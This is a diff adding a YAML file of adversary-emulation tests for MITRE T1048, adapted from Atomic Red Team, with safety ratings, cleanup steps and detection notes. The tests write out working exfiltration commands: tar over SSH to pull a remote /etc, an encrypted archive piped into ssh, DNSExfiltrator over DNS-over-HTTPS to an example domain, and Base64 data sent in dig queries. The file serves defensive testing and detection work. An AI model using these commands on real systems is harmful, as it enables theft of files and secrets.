@@ -1,0 +1,242 @@
+attack_technique: T1048
+display_name: Exfiltration Over Alternative Protocol
+tactics:
+  - exfiltration
+description: |
+  Adversaries send data out over protocols other than their command channel, such as SSH, DNS and DNS-over-HTTPS, which often get less inspection than web traffic.
+defenses:
+  - Egress filtering and DNS monitoring for long, high-entropy subdomains.
+  - Blocking DNS-over-HTTPS except through approved resolvers.
+tests:
+  - id: df9868f1-e365-44b4-a860-44a72cee5d40
+    name: Remote /etc pulled over SSH with tar
+    description: Runs tar over SSH on a remote host and streams its /etc folder back as a compressed archive.
+    source:
+      type: art
+      art_guid: f6786cc8-beda-4915-a4d6-ac2f193bb988
+      art_name: Exfiltration Over Alternative Protocol - SSH
+      changes: The host has no default (ART's target.example.com) and SSH must work with a key; the archive goes to
+        a private folder instead of the current folder and is deleted in cleanup, which is verified; success checks
+        the archive arrived.
+    platforms:
+      - macos
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      domain:
+        description: SSH destination (host or user@host). Required.
+        type: string
+        default: ''
+    dependencies:
+      - check: '[ -n "#{domain}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 #{domain} true'
+        shell: sh
+        description: domain is set and SSH to it works without a password prompt (key authentication)
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1048"
+        mkdir -p "$d" && chmod 700 "$d" || exit 1
+        ssh -o BatchMode=yes #{domain} "(cd /etc && tar -zcf - *)" > "$d/etc.tar.gz" 2>/dev/null
+        tar tzf "$d/etc.tar.gz" >/dev/null 2>&1 || exit 1
+    success_criteria: The remote /etc arrives as an archive.
+    cleanup:
+      shell: sh
+      command: rm -rf "${TMPDIR:-/tmp}/simtest-T1048"
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1048" ]'
+    analyst_notes:
+      triage: 'Bulk data leaving over SSH (tar or openssl piped into ssh), DNS queries with long encoded subdomains
+        to one domain (dig, DoH from scripts: DNSExfiltrator), and DNS-over-HTTPS from processes that are not browsers.'
+      false_positives: Backups over SSH and some CDNs use long DNS names; tar piped into ssh from user hosts and high-entropy
+        subdomains are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048/T1048.yaml
+
+  - id: bf157b96-37f4-46f8-83e5-7d505861e816
+    name: Encrypted archive pushed to a remote host over SSH
+    description: Archives a folder with tar, encrypts it with openssl des3 and streams it to a remote host over SSH.
+    source:
+      type: art
+      art_guid: 7c3cb337-35ae-4d06-bf03-3032ed2ec268
+      art_name: Exfiltration Over Alternative Protocol - SSH
+      changes: ART archives every home folder under /Users and writes the result to the remote root folder; this test
+        archives a decoy folder it creates and writes to the remote user's home; the host has no default and SSH must
+        work with a key; success checks the file arrived; cleanup deletes it remotely and locally, and is verified.
+    platforms:
+      - macos
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      domain:
+        description: SSH destination (host or user@host). Required.
+        type: string
+        default: ''
+      password:
+        description: Encryption password.
+        type: string
+        default: simtest
+    dependencies:
+      - check: '[ -n "#{domain}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 #{domain} true'
+        shell: sh
+        description: domain is set and SSH to it works without a password prompt (key authentication)
+      - check: command -v openssl >/dev/null 2>&1
+        shell: sh
+        description: openssl is installed
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1048"-push
+        mkdir -p "$d/decoy" && chmod 700 "$d" || exit 1
+        echo "SimTest T1048 decoy data" > "$d/decoy/report.txt"
+        tar czpf - -C "$d" decoy | openssl des3 -salt -pbkdf2 -pass pass:#{password} | ssh -o BatchMode=yes #{domain} "cat > simtest-T1048.tar.gz.enc" || exit 1
+        ssh -o BatchMode=yes #{domain} "test -s simtest-T1048.tar.gz.enc" || exit 1
+    success_criteria: The encrypted archive arrives.
+    cleanup:
+      shell: sh
+      command: |
+        ssh -o BatchMode=yes #{domain} "rm -f simtest-T1048.tar.gz.enc" 2>/dev/null
+        rm -rf "${TMPDIR:-/tmp}/simtest-T1048"-push
+        true
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1048"-push ] && ! ssh -o BatchMode=yes #{domain} "test -e simtest-T1048.tar.gz.enc"
+        2>/dev/null'
+    analyst_notes:
+      triage: 'Bulk data leaving over SSH (tar or openssl piped into ssh), DNS queries with long encoded subdomains
+        to one domain (dig, DoH from scripts: DNSExfiltrator), and DNS-over-HTTPS from processes that are not browsers.'
+      false_positives: Backups over SSH and some CDNs use long DNS names; tar piped into ssh from user hosts and high-entropy
+        subdomains are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048/T1048.yaml
+
+  - id: 43727465-6718-4d26-aa00-9eb85ab0760a
+    name: File exfiltrated over DNS-over-HTTPS with DNSExfiltrator
+    description: Uses DNSExfiltrator's PowerShell client to send a file as encrypted DNS queries for subdomains of
+      a domain, through Google's DNS-over-HTTPS service.
+    source:
+      type: art
+      art_guid: c943d285-ada3-45ca-b3aa-7cd6500c6a48
+      art_name: DNSExfiltration (doh)
+      changes: The script comes from the hash-pinned manifest at the commit ART uses; the file sent is the public
+        script itself, as in ART; the default domain is a reserved example domain, so the queries reach no attacker
+        server; point domain at a lab DNSExfiltrator server to receive the data; success checks the client finished.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      password:
+        description: Encryption password.
+        type: string
+        default: simtest
+      domain:
+        description: Domain whose name servers receive the data.
+        type: string
+        default: simtest-exfil.example.com
+      doh:
+        description: DoH provider (google or cloudflare).
+        type: string
+        default: google
+      time:
+        description: Milliseconds between queries.
+        type: string
+        default: '500'
+    dependencies:
+      - tool: dnsexfiltrator
+    execute:
+      shell: powershell
+      command: |
+        Import-Module "#{tool:dnsexfiltrator}"
+        if (-not (Get-Command Invoke-DNSExfiltrator -ErrorAction SilentlyContinue)) { Write-Error "DNSExfiltrator did not load (blocked?)"; exit 1 }
+        try { Invoke-DNSExfiltrator -i "#{tool:dnsexfiltrator}" -d #{domain} -p #{password} -DoHProvider #{doh} -t #{time} } catch { Write-Error $_; exit 1 }
+        exit 0
+      timeout_seconds: 1200
+    success_criteria: DNSExfiltrator sends the file.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'Bulk data leaving over SSH (tar or openssl piped into ssh), DNS queries with long encoded subdomains
+        to one domain (dig, DoH from scripts: DNSExfiltrator), and DNS-over-HTTPS from processes that are not browsers.'
+      false_positives: Backups over SSH and some CDNs use long DNS names; tar piped into ssh from user hosts and high-entropy
+        subdomains are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048/T1048.yaml
+
+  - id: a2c2761c-50ed-40c9-b23d-267926d0f24e
+    name: Data sent as a Base64 subdomain in a dig query
+    description: Encodes a string in Base64 and sends it as the subdomain of a DNS query with dig, the simplest form
+      of DNS exfiltration.
+    source:
+      type: art
+      art_guid: a27916da-05f2-4316-a3ee-feec67a437be
+      art_name: Exfiltrate Data using DNS Queries via dig
+      changes: The data is a harmless test string; skipped where dig is not installed (ART installs it); success checks
+        the query went out.
+    platforms:
+      - macos
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      dns_port:
+        description: DNS port.
+        type: string
+        default: '53'
+      attacker_dns_server:
+        description: DNS server to query.
+        type: string
+        default: 8.8.8.8
+      secret_info:
+        description: Data to encode.
+        type: string
+        default: this is a secret info
+    dependencies:
+      - check: command -v dig >/dev/null 2>&1
+        shell: sh
+        description: dig is installed
+    execute:
+      shell: bash
+      command: |
+        out=$(dig @#{attacker_dns_server} -p #{dns_port} "$(echo "#{secret_info}" | base64 | tr -d "=\n").google.com" 2>&1)
+        echo "$out"
+        echo "$out" | grep -q "status:" || exit 1
+    success_criteria: dig sends the query.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: 'Bulk data leaving over SSH (tar or openssl piped into ssh), DNS queries with long encoded subdomains
+        to one domain (dig, DoH from scripts: DNSExfiltrator), and DNS-over-HTTPS from processes that are not browsers.'
+      false_positives: Backups over SSH and some CDNs use long DNS names; tar piped into ssh from user hosts and high-entropy
+        subdomains are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1048/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1048/T1048.yaml
